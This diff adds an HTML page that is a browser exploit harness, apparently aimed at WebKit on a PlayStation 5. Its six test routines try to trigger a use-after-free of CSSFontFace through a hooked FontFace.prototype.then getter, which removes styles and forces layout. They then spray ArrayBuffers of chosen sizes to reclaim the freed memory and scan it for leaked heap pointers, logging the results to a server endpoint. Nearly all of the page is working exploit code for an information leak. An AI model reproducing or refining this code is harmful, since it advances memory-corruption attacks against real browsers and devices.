@@ -1,0 +1,487 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S27</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S27: CSSFontFace UAF — FontFace.prototype.then</h2>
+<p style="color:#ff0">INFO LEAK via CSSFontFace UAF (separate from Canvas UAF)</p>
+<p style="color:#ff0">ISO_MALLOC=OFF, CSSFontFace=168 bytes, bmalloc class=192</p>
+<p style="color:#f00">Strategy: .then getter fires during thenable check,</p>
+<p style="color:#f00">remove style + force layout inside getter = free CSSFontFace,</p>
+<p style="color:#f00">spray AB(192) = reclaim, engine writes heap ptrs at +0x58/+0x68</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: .then probe</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: UAF + AB(192)</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: UAF + delayed read</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: Multi-size scan</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: Promise.resolve trick</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: Safe probe only</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+
+// Minimal valid TrueType font (Base64) — single glyph, ~300 bytes
+// This is a minimal but VALID .ttf so the browser will load and parse it
+var MINI_FONT_B64="AAEAAAALAIAAAwAwR1NVQiCLJXoAAAE0AAAAVE9TLzJADEryAAABiAAAAFZjbWFwAA0D3gAAAeAAAAEqZ2x5ZgAAAAAAAAMMAAAAAGhlYWQMjCL+AAAAvAAAADZoaGVhB8IDxgAAAPQAAAAkaG10eAoAAAAAAAHgAAAACGxvY2EAAAAAAAAAAwwAAAAEbWF4cAAEAAEAAAEYAAAAIG5hbWUMKhSyAAADDAAAAeRwb3N0AAMAAAAABPAAAAAgAAEAAAABAACo7hy0Xw889QALBAAAAAAA2BdkbwAAAADYF2RvAAAAAAAAAAAAAAgAAgAAAAAAAAABAAAIAAAAAAsAAAAAAAAAAAAAAAAAAAACAAEAAAACAAEAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAABYAAEAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA";
+
+function dumpAB(tag, ab, offset, count){
+  var u32=new Uint32Array(ab);
+  var f64=new Float64Array(ab);
+  for(var i=offset;i<Math.min(offset+count, u32.length);i+=2){
+    var hi=u32[i+1]>>>0, lo=u32[i]>>>0;
+    var byteOff=i*4;
+    L(tag+": +0x"+byteOff.toString(16)+" = 0x"+hex32(hi)+hex32(lo)+" f64="+f64[i/2]);
+    // Check for pointer patterns (PS5 user heap)
+    if((hi>=0x00000010 && hi<=0x000000FF) || (hi>=0x7f000000 && hi<=0x7fffffff)){
+      L(tag+": *** POSSIBLE HEAP POINTER at +0x"+byteOff.toString(16)+"! ***");
+    }
+  }
+}
+
+// === F: Safe probe — check .then getter, font loading ===
+function testF(){
+  L("=== S27-F: Safe probe ===");
+
+  // Check FontFace.prototype.then
+  var hasThen="then" in FontFace.prototype;
+  L("F: FontFace.prototype.then exists: "+hasThen);
+
+  var thenDesc=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  if(thenDesc){
+    L("F: .then type: "+(thenDesc.get?"getter":"value"));
+    L("F: .then configurable: "+thenDesc.configurable);
+  }else{
+    L("F: .then not own property — checking up chain");
+    var proto=FontFace.prototype;
+    while(proto){
+      thenDesc=Object.getOwnPropertyDescriptor(proto, "then");
+      if(thenDesc){L("F: found .then on "+proto.constructor.name);break;}
+      proto=Object.getPrototypeOf(proto);
+    }
+  }
+
+  // Create @font-face via style element
+  var style=document.createElement("style");
+  style.textContent='@font-face { font-family: "TestFont27"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+  L("F: @font-face style added");
+
+  // Check document.fonts
+  L("F: document.fonts.size="+document.fonts.size);
+  document.fonts.forEach(function(face){
+    L("F: face family='"+face.family+"' status="+face.status);
+  });
+
+  // Try loading
+  document.fonts.load("12px TestFont27").then(function(faces){
+    L("F: load resolved, faces="+faces.length);
+    for(var i=0;i<faces.length;i++){
+      L("F: face["+i+"] family='"+faces[i].family+"' status="+faces[i].status);
+    }
+
+    // Check if FontFace is thenable (has .then)
+    var face=faces[0];
+    if(face){
+      L("F: face.then="+typeof face.then);
+      L("F: face has .then: "+("then" in face));
+      // Don't call .then — just check
+    }
+
+    // Cleanup
+    document.head.removeChild(style);
+    L("=== S27-F DONE ===");
+  }).catch(function(e){
+    L("F: load error: "+e.message);
+    document.head.removeChild(style);
+    L("=== S27-F DONE ===");
+  });
+}
+
+// === A: .then getter interception probe ===
+function testA(){
+  L("=== S27-A: .then getter probe ===");
+
+  // Install custom .then getter on FontFace.prototype
+  var origThen=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  var thenCalled=false;
+  var thenCallCount=0;
+
+  Object.defineProperty(FontFace.prototype, "then", {
+    get: function(){
+      thenCallCount++;
+      L("A: .then GETTER FIRED! count="+thenCallCount+" this="+this.constructor.name+" family="+this.family+" status="+this.status);
+
+      // Return undefined — FontFace is NOT thenable
+      // This prevents Promise from treating it as a thenable
+      return undefined;
+    },
+    configurable: true
+  });
+
+  var style=document.createElement("style");
+  style.textContent='@font-face { font-family: "ProbeFont"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+
+  document.fonts.load("12px ProbeFont").then(function(faces){
+    L("A: load resolved, faces="+faces.length+" thenCallCount="+thenCallCount);
+
+    // Restore original
+    if(origThen){
+      Object.defineProperty(FontFace.prototype, "then", origThen);
+    }else{
+      delete FontFace.prototype.then;
+    }
+
+    document.head.removeChild(style);
+    L("=== S27-A DONE ===");
+  }).catch(function(e){
+    L("A: load error: "+e.message);
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+    document.head.removeChild(style);
+    L("=== S27-A DONE ===");
+  });
+}
+
+// === B: UAF + AB(192) spray — the main attack ===
+function testB(){
+  L("=== S27-B: CSSFontFace UAF + AB(192) ===");
+
+  var origThen=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  var sprayABs=[];
+  var uafTriggered=false;
+
+  // Install .then getter that triggers UAF
+  Object.defineProperty(FontFace.prototype, "then", {
+    get: function(){
+      if(uafTriggered) return undefined;
+      uafTriggered=true;
+      L("B: .then getter fired! Triggering UAF...");
+
+      // Step 1: Remove ALL @font-face style elements — frees CSSFontFace
+      var styles=document.querySelectorAll("style[data-s27]");
+      for(var i=0;i<styles.length;i++){
+        styles[i].parentNode.removeChild(styles[i]);
+      }
+      L("B: style elements removed");
+
+      // Step 2: Force layout — triggers style recalculation = CSSFontFace destruction
+      var dummy=document.body.offsetWidth;
+      L("B: forced layout (offsetWidth="+dummy+")");
+
+      // Step 3: Spray AB(192) to reclaim freed 192-byte slot
+      for(var i=0;i<500;i++){
+        var ab=new ArrayBuffer(192);
+        // Fill with marker pattern — zeros so we can detect engine writes
+        // DON'T fill — leave zeroed so engine-written pointers stand out
+        sprayABs.push(ab);
+      }
+      L("B: sprayed 500 x AB(192)");
+
+      // Return undefined — not thenable
+      return undefined;
+    },
+    configurable: true
+  });
+
+  var style=document.createElement("style");
+  style.setAttribute("data-s27", "1");
+  style.textContent='@font-face { font-family: "UAFFont"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+
+  document.fonts.load("12px UAFFont").then(function(faces){
+    L("B: load resolved, faces="+faces.length);
+
+    // Restore .then
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+
+    // Wait 100ms for engine to write heap pointers
+    setTimeout(function(){
+      L("B: checking ABs for heap pointers (100ms delay)...");
+      var found=0;
+      for(var i=0;i<sprayABs.length;i++){
+        var u32=new Uint32Array(sprayABs[i]);
+        var nonzero=false;
+        for(var j=0;j<u32.length;j++){
+          if(u32[j]!==0){nonzero=true;break;}
+        }
+        if(nonzero){
+          found++;
+          L("B: AB["+i+"] has non-zero data!");
+          dumpAB("B-AB"+i, sprayABs[i], 0, Math.min(48, u32.length));
+        }
+      }
+      L("B: "+found+"/"+sprayABs.length+" ABs have non-zero data");
+
+      if(found===0){
+        L("B: all ABs zero — engine didn't write, or CSSFontFace not freed");
+      }
+
+      sprayABs=null;
+      L("=== S27-B DONE ===");
+    }, 100);
+  }).catch(function(e){
+    L("B: load error: "+e.message);
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+    L("=== S27-B DONE ===");
+  });
+}
+
+// === C: UAF + delayed reads at multiple intervals ===
+function testC(){
+  L("=== S27-C: UAF + delayed reads ===");
+
+  var origThen=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  var sprayABs=[];
+  var uafTriggered=false;
+
+  Object.defineProperty(FontFace.prototype, "then", {
+    get: function(){
+      if(uafTriggered) return undefined;
+      uafTriggered=true;
+      L("C: .then getter — removing style + layout + spray");
+
+      var styles=document.querySelectorAll("style[data-s27c]");
+      for(var i=0;i<styles.length;i++) styles[i].parentNode.removeChild(styles[i]);
+      document.body.offsetWidth;
+
+      // Spray with MORE ABs and also try size 176, 192, 208
+      var sizes=[176, 192, 208];
+      for(var si=0;si<sizes.length;si++){
+        var sz=sizes[si];
+        for(var i=0;i<200;i++){
+          var ab=new ArrayBuffer(sz);
+          ab._size=sz;
+          ab._idx=i;
+          sprayABs.push(ab);
+        }
+      }
+      L("C: sprayed "+sprayABs.length+" ABs (176/192/208)");
+      return undefined;
+    },
+    configurable: true
+  });
+
+  var style=document.createElement("style");
+  style.setAttribute("data-s27c", "1");
+  style.textContent='@font-face { font-family: "UAFFont2"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+
+  document.fonts.load("12px UAFFont2").then(function(){
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+
+    // Check at multiple delays
+    var delays=[10, 30, 60, 100, 200, 500];
+    var delayIdx=0;
+
+    function checkDelay(){
+      if(delayIdx>=delays.length){
+        sprayABs=null;
+        L("=== S27-C DONE ===");
+        return;
+      }
+      var delay=delays[delayIdx++];
+      setTimeout(function(){
+        L("C: checking at "+delay+"ms...");
+        var found=0;
+        for(var i=0;i<sprayABs.length;i++){
+          var u32=new Uint32Array(sprayABs[i]);
+          for(var j=0;j<u32.length;j++){
+            if(u32[j]!==0){
+              found++;
+              L("C: AB["+i+"] size="+sprayABs[i]._size+" idx="+sprayABs[i]._idx+" non-zero at u32["+j+"]="+hex32(u32[j]));
+              dumpAB("C-"+delay+"ms-AB"+i, sprayABs[i], 0, Math.min(48, u32.length));
+              break;
+            }
+          }
+          if(found>=5) break; // Don't dump too many
+        }
+        L("C: "+delay+"ms — "+found+" ABs with data");
+        checkDelay();
+      }, delay);
+    }
+    checkDelay();
+  }).catch(function(e){
+    L("C: error: "+e.message);
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+    L("=== S27-C DONE ===");
+  });
+}
+
+// === D: Multi-size scan — determine CSSFontFace actual bmalloc class ===
+function testD(){
+  L("=== S27-D: Multi-size scan ===");
+
+  var origThen=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  var allABs={};
+  var uafTriggered=false;
+
+  // Try many sizes to find the right bmalloc class
+  var sizes=[128,144,160,176,192,208,224,240,256,288,320];
+
+  Object.defineProperty(FontFace.prototype, "then", {
+    get: function(){
+      if(uafTriggered) return undefined;
+      uafTriggered=true;
+      L("D: .then getter — UAF trigger + multi-size spray");
+
+      var styles=document.querySelectorAll("style[data-s27d]");
+      for(var i=0;i<styles.length;i++) styles[i].parentNode.removeChild(styles[i]);
+      document.body.offsetWidth;
+
+      for(var si=0;si<sizes.length;si++){
+        var sz=sizes[si];
+        allABs[sz]=[];
+        for(var i=0;i<100;i++){
+          var ab=new ArrayBuffer(sz);
+          allABs[sz].push(ab);
+        }
+      }
+      L("D: sprayed "+sizes.length+" sizes x 100 each");
+      return undefined;
+    },
+    configurable: true
+  });
+
+  var style=document.createElement("style");
+  style.setAttribute("data-s27d", "1");
+  style.textContent='@font-face { font-family: "ScanFont"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+
+  document.fonts.load("12px ScanFont").then(function(){
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+
+    setTimeout(function(){
+      L("D: checking all sizes at 200ms...");
+      for(var si=0;si<sizes.length;si++){
+        var sz=sizes[si];
+        var abs=allABs[sz];
+        var hitCount=0;
+        for(var i=0;i<abs.length;i++){
+          var u32=new Uint32Array(abs[i]);
+          for(var j=0;j<u32.length;j++){
+            if(u32[j]!==0){
+              hitCount++;
+              if(hitCount<=2){
+                dumpAB("D-sz"+sz+"-AB"+i, abs[i], 0, Math.min(48, u32.length));
+              }
+              break;
+            }
+          }
+        }
+        L("D: size "+sz+" — "+hitCount+"/"+abs.length+" non-zero");
+      }
+      allABs=null;
+      L("=== S27-D DONE ===");
+    }, 200);
+  }).catch(function(e){
+    L("D: error: "+e.message);
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+    L("=== S27-D DONE ===");
+  });
+}
+
+// === E: Promise.resolve trick — force thenable check on FontFace ===
+function testE(){
+  L("=== S27-E: Promise.resolve thenable check ===");
+
+  var origThen=Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+  var sprayABs=[];
+  var uafTriggered=false;
+
+  Object.defineProperty(FontFace.prototype, "then", {
+    get: function(){
+      if(uafTriggered) return undefined;
+      uafTriggered=true;
+      L("E: .then getter fired via Promise.resolve!");
+
+      // UAF: remove font + layout
+      var styles=document.querySelectorAll("style[data-s27e]");
+      for(var i=0;i<styles.length;i++) styles[i].parentNode.removeChild(styles[i]);
+      document.body.offsetWidth;
+
+      for(var i=0;i<500;i++){
+        sprayABs.push(new ArrayBuffer(192));
+      }
+      L("E: sprayed 500 x AB(192)");
+      return undefined;
+    },
+    configurable: true
+  });
+
+  // Create font
+  var style=document.createElement("style");
+  style.setAttribute("data-s27e", "1");
+  style.textContent='@font-face { font-family: "PromFont"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+  document.head.appendChild(style);
+
+  // Load font first, THEN use Promise.resolve on the FontFace
+  document.fonts.load("12px PromFont").then(function(faces){
+    L("E: font loaded, faces="+faces.length);
+    if(faces.length===0){
+      L("E: no faces loaded — trying fonts.forEach");
+      document.fonts.forEach(function(f){
+        L("E: found face '"+f.family+"' status="+f.status);
+      });
+    }
+
+    // Now create a NEW FontFace and use Promise.resolve
+    // This triggers thenable check on the FontFace object
+    var style2=document.createElement("style");
+    style2.setAttribute("data-s27e", "1");
+    style2.textContent='@font-face { font-family: "PromFont2"; src: url(data:font/truetype;base64,'+MINI_FONT_B64+'); }';
+    document.head.appendChild(style2);
+
+    var face2=new FontFace("PromFont2", "url(data:font/truetype;base64,"+MINI_FONT_B64+")");
+
+    // face2.load() returns a promise, but face2 itself is checked for .then
+    // by the promise machinery when returned from a .then callback
+    uafTriggered=false; // Reset for this attempt
+
+    // Promise.resolve(face2) calls face2.then if it exists
+    Promise.resolve(face2).then(function(result){
+      L("E: Promise.resolve resolved with: "+typeof result);
+    }).catch(function(e){
+      L("E: Promise.resolve rejected: "+e.message);
+    });
+
+    // Check after delay
+    setTimeout(function(){
+      if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+      else delete FontFace.prototype.then;
+
+      L("E: checking ABs...");
+      var found=0;
+      for(var i=0;i<sprayABs.length;i++){
+        var u32=new Uint32Array(sprayABs[i]);
+        for(var j=0;j<u32.length;j++){
+          if(u32[j]!==0){
+            found++;
+            if(found<=3) dumpAB("E-AB"+i, sprayABs[i], 0, 48);
+            break;
+          }
+        }
+      }
+      L("E: "+found+"/"+sprayABs.length+" non-zero");
+      sprayABs=null;
+      L("=== S27-E DONE ===");
+    }, 200);
+  }).catch(function(e){
+    L("E: load error: "+e.message);
+    if(origThen) Object.defineProperty(FontFace.prototype, "then", origThen);
+    else delete FontFace.prototype.then;
+    L("=== S27-E DONE ===");
+  });
+}
+</script>
+</body>
+</html>
